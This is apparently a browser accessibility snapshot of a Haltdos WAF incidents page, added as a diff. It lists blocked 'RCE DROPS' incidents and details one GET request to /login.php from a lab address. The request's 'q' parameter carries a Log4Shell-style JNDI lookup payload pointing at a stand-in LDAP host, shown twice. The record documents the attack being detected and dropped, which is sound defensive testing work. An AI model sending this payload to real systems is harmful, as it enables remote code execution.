@@ -1,0 +1,354 @@
+- generic [ref=f51e3]:
+  - navigation [ref=f51e4]:
+    - generic [ref=f51e5]:
+      - link "" [ref=f51e7] [cursor=pointer]:
+        - /url: javascript:void(0)
+      - list [ref=f51e10]:
+        - listitem [ref=f51e11]:
+          - link [ref=f51e12] [cursor=pointer]:
+            - /url: javascript:void(0);
+          - text:    
+  - generic [ref=f51e16]:
+    - complementary [ref=f51e17]:
+      - generic [ref=f51e18]:
+        - generic [ref=f51e19]:
+          - link [ref=f51e20] [cursor=pointer]:
+            - /url: /
+            - img "Haltdos" [ref=f51e22]
+          - link "" [ref=f51e23] [cursor=pointer]:
+            - /url: javascript:void(0);
+            - text: 
+        - list [ref=f51e25]:
+          - listitem [ref=f51e26]:
+            - link "Back" [ref=f51e27] [cursor=pointer]:
+              - /url: /stack/VAEN4OOVDW
+              - img [aria-hidden] [ref=f51e28]: 
+              - text: Back
+          - listitem [ref=f51e30]:
+            - link "Listeners" [ref=f51e31] [cursor=pointer]:
+              - /url: /stack/VAEN4OOVDW/adc
+              - img [aria-hidden] [ref=f51e32]: 
+              - text: Listeners
+          - listitem [ref=f51e34]:
+            - link "Incidents" [ref=f51e35] [cursor=pointer]:
+              - /url: /stack/VAEN4OOVDW/adc/incidents
+              - img [aria-hidden] [ref=f51e36]: 
+              - text: Incidents
+          - listitem [ref=f51e38]:
+            - link "Session Table" [ref=f51e39] [cursor=pointer]:
+              - /url: /stack/VAEN4OOVDW/adc/sessions
+              - img [aria-hidden] [ref=f51e40]: 
+              - text: Session Table
+          - listitem [ref=f51e42]:
+            - link "Settings" [ref=f51e43] [cursor=pointer]:
+              - /url: javascript:void(0);
+              - img [aria-hidden] [ref=f51e44]: 
+              - text: Settings
+          - listitem [ref=f51e46]:
+            - link "Tools" [ref=f51e47] [cursor=pointer]:
+              - /url: javascript:void(0);
+              - img [aria-hidden] [ref=f51e48]: 
+              - text: Tools
+    - generic [ref=f51e50]:
+      - paragraph [ref=f51e51]:
+        - generic [ref=f51e52]:
+          - text: Stacks /
+          - link "VAEN4OOVDW" [ref=f51e53] [cursor=pointer]:
+            - /url: /stack/VAEN4OOVDW
+          - text: / Apps / WAF
+      - generic [ref=f51e54]:
+        - heading "Incidents" [level=4] [ref=f51e56]
+        - group [ref=f51e58]:
+          - generic [ref=f51e59]:
+            - checkbox "Auto Refresh" [ref=f51e60]
+            - generic [ref=f51e61] [cursor=pointer]
+            - generic [ref=f51e64]: Auto Refresh
+      - generic [ref=f51e66]:
+        - generic [ref=f51e67]:
+          - generic [ref=f51e68]:
+            - generic [ref=f51e70]:
+              - generic [ref=f51e71]: 
+              - listbox [aria-hidden] [ref=f51e73]
+              - combobox [ref=f51e76] [cursor=pointer]:
+                - list [ref=f51e77]:
+                  - listitem [ref=f51e78]:
+                    - searchbox [ref=f51e79]
+            - generic [ref=f51e80] [cursor=pointer]: 
+          - list [ref=f51e82]:
+            - listitem [ref=f51e83] [cursor=pointer]:
+              - link "63e86d5dc75542d4900a6e0afa666ab4 dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e86]:
+                - /url: javascript:Incidents.showIncident('0', '63e86d5dc75542d4900a6e0afa666ab4');
+                - heading "63e86d5dc75542d4900a6e0afa666ab4" [level=6] [ref=f51e87]
+                - generic [ref=f51e88]: dwvanirajan
+                - generic [ref=f51e89]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e90]: DROP
+            - separator [ref=f51e91]
+            - listitem [ref=f51e92] [cursor=pointer]:
+              - link "777502f7f468bcd99ff5aa0abb8a2260 dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e95]:
+                - /url: javascript:Incidents.showIncident('1', '777502f7f468bcd99ff5aa0abb8a2260');
+                - heading "777502f7f468bcd99ff5aa0abb8a2260" [level=6] [ref=f51e96]
+                - generic [ref=f51e97]: dwvanirajan
+                - generic [ref=f51e98]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e99]: DROP
+            - separator [ref=f51e100]
+            - listitem [ref=f51e101] [cursor=pointer]:
+              - link "b5aec442f0923a6e96c22ea992e4e0e2 dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e104]:
+                - /url: javascript:Incidents.showIncident('2', 'b5aec442f0923a6e96c22ea992e4e0e2');
+                - heading "b5aec442f0923a6e96c22ea992e4e0e2" [level=6] [ref=f51e105]
+                - generic [ref=f51e106]: dwvanirajan
+                - generic [ref=f51e107]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e108]: DROP
+            - separator [ref=f51e109]
+            - listitem [ref=f51e110] [cursor=pointer]:
+              - link "2c2d2e8ac8c2677c76d806d301bffa4d dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e113]:
+                - /url: javascript:Incidents.showIncident('3', '2c2d2e8ac8c2677c76d806d301bffa4d');
+                - heading "2c2d2e8ac8c2677c76d806d301bffa4d" [level=6] [ref=f51e114]
+                - generic [ref=f51e115]: dwvanirajan
+                - generic [ref=f51e116]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e117]: DROP
+            - separator [ref=f51e118]
+            - listitem [ref=f51e119] [cursor=pointer]:
+              - link "aa9ab58f5aa1499ac352a388bab926ef dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e122]:
+                - /url: javascript:Incidents.showIncident('4', 'aa9ab58f5aa1499ac352a388bab926ef');
+                - heading "aa9ab58f5aa1499ac352a388bab926ef" [level=6] [ref=f51e123]
+                - generic [ref=f51e124]: dwvanirajan
+                - generic [ref=f51e125]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e126]: DROP
+            - separator [ref=f51e127]
+            - listitem [ref=f51e128] [cursor=pointer]:
+              - link "86181d47a9bb944bde0da52fbb04b0ef dwvanirajan 27-11-2026 13:14:33 +0545 DROP" [ref=f51e131]:
+                - /url: javascript:Incidents.showIncident('5', '86181d47a9bb944bde0da52fbb04b0ef');
+                - heading "86181d47a9bb944bde0da52fbb04b0ef" [level=6] [ref=f51e132]
+                - generic [ref=f51e133]: dwvanirajan
+                - generic [ref=f51e134]: 27-11-2026 13:14:33 +0545
+                - generic [ref=f51e135]: DROP
+            - separator [ref=f51e136]
+            - listitem [ref=f51e137] [cursor=pointer]:
+              - link "984f014aa66d6928d6822b4b72d2e300 dwvanirajan 27-11-2026 13:14:02 +0545 DROP" [ref=f51e140]:
+                - /url: javascript:Incidents.showIncident('6', '984f014aa66d6928d6822b4b72d2e300');
+                - heading "984f014aa66d6928d6822b4b72d2e300" [level=6] [ref=f51e141]
+                - generic [ref=f51e142]: dwvanirajan
+                - generic [ref=f51e143]: 27-11-2026 13:14:02 +0545
+                - generic [ref=f51e144]: DROP
+            - separator [ref=f51e145]
+            - listitem [ref=f51e146] [cursor=pointer]:
+              - link "87cdd7661a9d54a49140f25510509ab6 dwvanirajan 27-11-2026 13:14:02 +0545 DROP" [ref=f51e149]:
+                - /url: javascript:Incidents.showIncident('7', '87cdd7661a9d54a49140f25510509ab6');
+                - heading "87cdd7661a9d54a49140f25510509ab6" [level=6] [ref=f51e150]
+                - generic [ref=f51e151]: dwvanirajan
+                - generic [ref=f51e152]: 27-11-2026 13:14:02 +0545
+                - generic [ref=f51e153]: DROP
+            - separator [ref=f51e154]
+            - listitem [ref=f51e155] [cursor=pointer]:
+              - link "6a8428800bce1b7ace6c9576a64eb3b9 dwvanirajan 27-11-2026 13:14:02 +0545 DROP" [ref=f51e158]:
+                - /url: javascript:Incidents.showIncident('8', '6a8428800bce1b7ace6c9576a64eb3b9');
+                - heading "6a8428800bce1b7ace6c9576a64eb3b9" [level=6] [ref=f51e159]
+                - generic [ref=f51e160]: dwvanirajan
+                - generic [ref=f51e161]: 27-11-2026 13:14:02 +0545
+                - generic [ref=f51e162]: DROP
+            - separator [ref=f51e163]
+            - listitem [ref=f51e164] [cursor=pointer]:
+              - link "66920e4cd0f9647625fb79712cbe5661 dwvanirajan 27-11-2026 13:13:41 +0545 DROP" [ref=f51e167]:
+                - /url: javascript:Incidents.showIncident('9', '66920e4cd0f9647625fb79712cbe5661');
+                - heading "66920e4cd0f9647625fb79712cbe5661" [level=6] [ref=f51e168]
+                - generic [ref=f51e169]: dwvanirajan
+                - generic [ref=f51e170]: 27-11-2026 13:13:41 +0545
+                - generic [ref=f51e171]: DROP
+            - separator [ref=f51e172]
+          - generic [ref=f51e174]:
+            - generic [ref=f51e175]:
+              - button "" [disabled]
+            - generic [ref=f51e176]: Page 1/20 (total 193)
+            - button "" [ref=f51e179] [cursor=pointer]
+        - generic [ref=f51e182]:
+          - generic [ref=f51e184]:
+            - generic [ref=f51e186]:
+              - generic [ref=f51e188]:
+                - generic [ref=f51e189]: Date Range
+                - textbox [ref=f51e190]: 11/27/2026 - 11/27/2026
+              - generic [ref=f51e192]:
+                - generic [ref=f51e193]: Category
+                - combobox [ref=f51e194]:
+                  - option "ALL" [selected]
+                  - option "DROP"
+                  - option "RECORD"
+                  - option "ERROR"
+                  - option "HEALTH"
+                  - option "LOG"
+              - generic [ref=f51e196]:
+                - generic [ref=f51e197]: Resource
+                - combobox [aria-hidden] [ref=f51e198]
+                - combobox [ref=f51e201] [cursor=pointer]:
+                  - textbox "WAF" [ref=f51e202]
+            - button "Export" [ref=f51e204] [cursor=pointer]
+          - generic [ref=f51e208]:
+            - generic [ref=f51e209]:
+              - heading "Incident Information" [level=6] [ref=f51e211]
+              - table [ref=f51e213]:
+                - rowgroup [ref=f51e214]:
+                  - row [ref=f51e215]:
+                    - columnheader "Key" [ref=f51e216]
+                    - columnheader "Value" [ref=f51e217]
+                - rowgroup [ref=f51e218]:
+                  - row [ref=f51e219]:
+                    - cell "Incident Id" [ref=f51e220]
+                    - cell "63e86d5dc75542d4900a6e0afa666ab4" [ref=f51e221]
+                  - row [ref=f51e222]:
+                    - cell "Timestamp" [ref=f51e223]
+                    - cell "Friday, November 27, 2026 1:14 PM" [ref=f51e224]
+                  - row [ref=f51e225]:
+                    - cell "Instance Id" [ref=f51e226]
+                    - cell "BC54CBOXRC" [ref=f51e227]
+                  - row [ref=f51e228]:
+                    - cell "Action" [ref=f51e229]
+                    - cell "DROP" [ref=f51e230]
+                  - row [ref=f51e231]:
+                    - cell "Attack Type" [ref=f51e232]
+                    - cell "RCE DROPS" [ref=f51e233]
+                  - row [ref=f51e234]:
+                    - cell "Attack Severity" [ref=f51e235]
+                    - cell "MEDIUM" [ref=f51e236]
+                  - row [ref=f51e237]:
+                    - cell "Rule Id" [ref=f51e238]
+                    - cell "005031004" [ref=f51e239]
+                  - row [ref=f51e240]:
+                    - cell "Match Zone" [ref=f51e241]
+                    - cell "ARGS" [ref=f51e242]
+            - generic [ref=f51e243]:
+              - heading "Request Information" [level=6] [ref=f51e245]
+              - table [ref=f51e247]:
+                - rowgroup [ref=f51e248]:
+                  - row [ref=f51e249]:
+                    - columnheader "Key" [ref=f51e250]
+                    - columnheader "Value" [ref=f51e251]
+                - rowgroup [ref=f51e252]:
+                  - row [ref=f51e253]:
+                    - cell "Method" [ref=f51e254]
+                    - cell "GET" [ref=f51e255]
+                  - row [ref=f51e256]:
+                    - cell "Uri" [ref=f51e257]
+                    - cell "/login.php" [ref=f51e258]
+                  - row [ref=f51e259]:
+                    - cell "Server" [ref=f51e260]
+                    - cell "dwvanirajan" [ref=f51e261]
+                  - row [ref=f51e262]:
+                    - cell "Request Status" [ref=f51e263]
+                    - cell "403" [ref=f51e264]
+                  - row [ref=f51e265]:
+                    - cell "Request Size" [ref=f51e266]
+                    - cell "128" [ref=f51e267]
+                  - row [ref=f51e268]:
+                    - cell "Duration" [ref=f51e269]
+                    - cell "0.000" [ref=f51e270]
+                  - row [ref=f51e271]:
+                    - cell "Port" [ref=f51e272]
+                    - cell "38562" [ref=f51e273]
+            - generic [ref=f51e274]:
+              - heading "Client Information" [level=6] [ref=f51e276]
+              - table [ref=f51e278]:
+                - rowgroup [ref=f51e279]:
+                  - row [ref=f51e280]:
+                    - columnheader "Key" [ref=f51e281]
+                    - columnheader "Value" [ref=f51e282]
+                - rowgroup [ref=f51e283]:
+                  - row [ref=f51e284]:
+                    - cell "Source IP" [ref=f51e285]
+                    - cell "10.254.252.30" [ref=f51e286]
+                  - row [ref=f51e287]:
+                    - cell "Destination IP" [ref=f51e288]
+                    - cell "10.254.252.31" [ref=f51e289]
+                  - row [ref=f51e290]:
+                    - cell "Country" [ref=f51e291]
+                    - cell "XX" [ref=f51e292]
+                  - row [ref=f51e293]:
+                    - cell "Device" [ref=f51e294]
+                    - cell "misc" [ref=f51e295]
+                  - row [ref=f51e296]:
+                    - cell "Operating System" [ref=f51e297]
+                    - cell "UNKNOWN" [ref=f51e298]
+                  - row [ref=f51e299]:
+                    - cell "Browser" [ref=f51e300]
+                    - cell "HTTP Library" [ref=f51e301]
+                  - row [ref=f51e302]:
+                    - cell "Bot Score" [ref=f51e303]
+                    - cell "75" [ref=f51e304]
+            - generic [ref=f51e305]:
+              - heading "Prod Rule Match Information" [level=6] [ref=f51e307]
+              - table [ref=f51e310]:
+                - rowgroup [ref=f51e311]:
+                  - row [ref=f51e312]:
+                    - columnheader "Rule Id" [ref=f51e313]
+                    - columnheader "Zone" [ref=f51e314]
+                    - columnheader "Variable" [ref=f51e315]
+                    - columnheader "Content" [ref=f51e316]
+                    - columnheader "Attack Type" [ref=f51e317]
+                    - columnheader "Tag" [ref=f51e318]
+                    - columnheader "Action" [ref=f51e319]
+                - rowgroup [ref=f51e320]:
+                  - row [ref=f51e321]:
+                    - cell "005031004" [ref=f51e322]
+                    - cell "ARGS" [ref=f51e323]
+                    - cell "q" [ref=f51e324]
+                    - 'cell "${jndi:ldap://lab.invalid/a}" [ref=f51e325]'
+                    - cell "RCE DROPS (DROP)" [ref=f51e326]
+                    - cell "OWASP 2021 [ A03 INJECTION ] OWASP 2017 [ A01 INJECTION ] OWASP API 2023 [ API10 UNSAFE CONSUMPTION OF APIS ] OWASP 2025 [ A05 INJECTION ]" [ref=f51e327]: OWASP 2021 [ A03 INJECTION ]OWASP 2017 [ A01 INJECTION ]OWASP API 2023 [ API10 UNSAFE CONSUMPTION OF APIS ]OWASP 2025 [ A05 INJECTION ]
+                    - cell [ref=f51e328]:
+                      - link "Move Rule to Staging":
+                        - /url: javascript:DropEvent.showMoveToStagingModal('s9zt734dwibmfmfc','005031004','jzc3q7xfbcicyzmk');
+                      - link "" [ref=f51e329] [cursor=pointer]:
+                        - /url: "#"
+            - generic [ref=f51e331]:
+              - heading "Staged Rule Match Information" [level=6] [ref=f51e333]
+              - table [ref=f51e336]:
+                - rowgroup [ref=f51e337]:
+                  - row [ref=f51e338]:
+                    - columnheader "Rule Id" [ref=f51e339]
+                    - columnheader "Zone" [ref=f51e340]
+                    - columnheader "Variable" [ref=f51e341]
+                    - columnheader "Content" [ref=f51e342]
+                    - columnheader "Attack Type" [ref=f51e343]
+                    - columnheader "Tag" [ref=f51e344]
+                    - columnheader "Action" [ref=f51e345]
+                - rowgroup
+            - generic [ref=f51e346]:
+              - heading "Request Headers" [level=6] [ref=f51e348]
+              - table [ref=f51e350]:
+                - rowgroup [ref=f51e351]:
+                  - row [ref=f51e352]:
+                    - columnheader "Key" [ref=f51e353]
+                    - columnheader "Value" [ref=f51e354]
+                - rowgroup [ref=f51e355]:
+                  - row [ref=f51e356]:
+                    - cell "user-agent" [ref=f51e357]
+                    - cell "curl/8.5.0" [ref=f51e358]
+                  - row [ref=f51e359]:
+                    - cell "accept" [ref=f51e360]
+                    - cell "*/*" [ref=f51e361]
+                  - row [ref=f51e362]:
+                    - cell "x-real-ip" [ref=f51e363]
+                    - cell "10.254.252.30" [ref=f51e364]
+                  - row [ref=f51e365]:
+                    - cell "x-forwarded-for" [ref=f51e366]
+                    - cell "10.254.252.30" [ref=f51e367]
+                  - row [ref=f51e368]:
+                    - cell "host" [ref=f51e369]
+                    - cell "10.254.252.31" [ref=f51e370]
+            - generic [ref=f51e371]:
+              - heading "Request Cookies" [level=6] [ref=f51e373]
+              - table [ref=f51e375]:
+                - rowgroup [ref=f51e376]:
+                  - row [ref=f51e377]:
+                    - columnheader "Key" [ref=f51e378]
+                    - columnheader "Value" [ref=f51e379]
+                - rowgroup
+            - generic [ref=f51e380]:
+              - heading "Request Params" [level=6] [ref=f51e382]
+              - table [ref=f51e384]:
+                - rowgroup [ref=f51e385]:
+                  - row [ref=f51e386]:
+                    - columnheader "Key" [ref=f51e387]
+                    - columnheader "Value" [ref=f51e388]
+                - rowgroup [ref=f51e389]:
+                  - row [ref=f51e390]:
+                    - cell "q" [ref=f51e391]
+                    - 'cell "${jndi:ldap://lab.invalid/a}" [ref=f51e392]'
